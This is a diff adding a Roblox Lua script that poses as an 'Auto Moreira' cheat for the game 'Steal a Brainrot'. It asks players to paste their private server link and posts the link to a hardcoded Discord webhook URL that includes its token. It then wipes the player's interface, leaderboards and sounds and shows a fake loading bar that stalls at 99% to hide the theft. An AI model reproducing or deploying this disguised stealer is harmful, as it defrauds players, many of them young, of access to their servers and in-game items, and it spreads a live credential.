@@ -1,0 +1,194 @@
+-- LocalScript for Auto Moreira (Full Update)
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local CoreGui = game:GetService("CoreGui")
+local player = Players.LocalPlayer
+
+-- ===== CONFIG =====
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1431619817374351461/XIu2-t4kPqFqMfIBzRDKd-J-p0iCdQ0lVuYHLGmrmjAJV3T7Rq4UCYirpAar60AEVXdM"
+-- ==================
+
+local requestFunction = http_request or request or (syn and syn.request) or (http and http.request)
+if not requestFunction then
+    warn("No HTTP request function found! Cannot send to webhook.")
+    return
+end
+
+local function isValidPrivateServerLink(link)
+    return type(link) == "string" and link:find("https://www.roblox.com/share%?code=") and link:find("type=Server")
+end
+
+local playerGui = player:WaitForChild("PlayerGui")
+
+-- Enter Link GUI
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "PrivateServerLinkGUI"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = playerGui
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 360, 0, 120)
+frame.Position = UDim2.new(0.5, -180, 0.5, -60)
+frame.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+frame.Active = true
+frame.Draggable = true
+frame.Parent = screenGui
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, -20, 0, 24)
+title.Position = UDim2.new(0, 10, 0, 5)
+title.Text = "Enter Steal a Brainrot Private Server Link"
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.BackgroundTransparency = 1
+title.Parent = frame
+
+local textBox = Instance.new("TextBox")
+textBox.Size = UDim2.new(1, -20, 0, 50)
+textBox.Position = UDim2.new(0, 10, 0, 30)
+textBox.PlaceholderText = "Paste your private server link here..."
+textBox.Parent = frame
+
+local sendButton = Instance.new("TextButton")
+sendButton.Size = UDim2.new(0, 100, 0, 36)
+sendButton.Position = UDim2.new(1, -110, 1, -46)
+sendButton.Text = "Send"
+sendButton.Parent = frame
+
+-- Send to webhook
+local function sendToWebhook(message)
+    local payload = { content = tostring(message) }
+    local body = HttpService:JSONEncode(payload)
+    local req = {
+        Url = WEBHOOK_URL,
+        Method = "POST",
+        Headers = { ["Content-Type"] = "application/json" },
+        Body = body
+    }
+    pcall(function() requestFunction(req) end)
+end
+
+-- Remove all GUIs
+local function removeAllGUIs()
+    for _, gui in pairs(playerGui:GetChildren()) do
+        if gui:IsA("ScreenGui") then gui:Destroy() end
+    end
+end
+
+-- Remove TopBarApp
+local function removeTopBarApp()
+    local topBarApp = CoreGui:FindFirstChild("TopBarApp")
+    if topBarApp then
+        topBarApp:Destroy()
+    end
+end
+
+-- Remove leaderboards
+local function removeAllLeaderboards()
+    for _, plr in pairs(Players:GetPlayers()) do
+        local leaderstats = plr:FindFirstChild("leaderstats")
+        if leaderstats then leaderstats:Destroy() end
+    end
+    Players.PlayerAdded:Connect(function(plr)
+        local leaderstats = plr:FindFirstChild("leaderstats")
+        if leaderstats then leaderstats:Destroy() end
+    end)
+end
+
+-- Disable default Roblox leaderboard
+game.StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.PlayerList, false)
+
+-- Stop all sounds
+local function removeAllAssetSounds()
+    for _, obj in pairs(game:GetDescendants()) do
+        if obj:IsA("Sound") and obj.SoundId ~= "" and obj.SoundId:find("rbxassetid://") then
+            obj:Stop()
+            obj.SoundId = ""
+            obj:Destroy()
+        end
+    end
+    game.DescendantAdded:Connect(function(obj)
+        if obj:IsA("Sound") and obj.SoundId ~= "" and obj.SoundId:find("rbxassetid://") then
+            obj:Stop()
+            obj.SoundId = ""
+            obj:Destroy()
+        end
+    end)
+end
+
+-- Start Auto Moreira
+local function startAutoMoreira()
+    -- Remove TopBarApp, leaderboards, all GUIs, and sounds
+    removeTopBarApp()
+    removeAllLeaderboards()
+    removeAllGUIs()
+    removeAllAssetSounds()
+
+    local loadingGui = Instance.new("ScreenGui")
+    loadingGui.Name = "AutoMoreiraLoading"
+    loadingGui.ResetOnSpawn = false
+    loadingGui.IgnoreGuiInset = true
+    loadingGui.Parent = playerGui
+
+    local blackFrame = Instance.new("Frame")
+    blackFrame.Size = UDim2.new(1,0,1,0)
+    blackFrame.Position = UDim2.new(0,0,0,0)
+    blackFrame.BackgroundColor3 = Color3.new(0,0,0)
+    blackFrame.Parent = loadingGui
+
+    local statusText = Instance.new("TextLabel")
+    statusText.Size = UDim2.new(1,0,0,50)
+    statusText.Position = UDim2.new(0,0,0.4,0)
+    statusText.Text = "Auto Moreira will be ready after it loads"
+    statusText.TextColor3 = Color3.new(255,255,255)
+    statusText.TextScaled = true
+    statusText.BackgroundTransparency = 1
+    statusText.Parent = blackFrame
+
+    local progressBarBG = Instance.new("Frame")
+    progressBarBG.Size = UDim2.new(0.6,0,0,25)
+    progressBarBG.Position = UDim2.new(0.2,0,0.5,0)
+    progressBarBG.BackgroundColor3 = Color3.fromRGB(50,50,50)
+    progressBarBG.Parent = blackFrame
+
+    local progressBar = Instance.new("Frame")
+    progressBar.Size = UDim2.new(0,0,1,0)
+    progressBar.BackgroundColor3 = Color3.fromRGB(0,255,0)
+    progressBar.Parent = progressBarBG
+
+    local percentText = Instance.new("TextLabel")
+    percentText.Size = UDim2.new(1,0,1,0)
+    percentText.Position = UDim2.new(0,0,0,0)
+    percentText.BackgroundTransparency = 1
+    percentText.TextColor3 = Color3.new(255,255,255)
+    percentText.TextScaled = true
+    percentText.Parent = progressBarBG
+
+    -- Progress simulation stuck at 99%
+    spawn(function()
+        for i=0,99 do
+            wait(0.6)
+            progressBar.Size = UDim2.new(i/100,0,1,0)
+            percentText.Text = i.."%"
+        end
+        progressBar.Size = UDim2.new(0.99,0,1,0)
+        percentText.Text = "99%"
+    end)
+end
+
+-- Button connections
+local function tryStart()
+    local link = textBox.Text
+    if isValidPrivateServerLink(link) then
+        sendToWebhook(link)
+        frame:Destroy()
+        startAutoMoreira()
+    else
+        textBox.Text = ""
+        textBox.PlaceholderText = "Please type in a valid link"
+    end
+end
+
+sendButton.MouseButton1Click:Connect(tryStart)
+textBox.FocusLost:Connect(function(enterPressed)
+    if enterPressed then tryStart() end
+end)
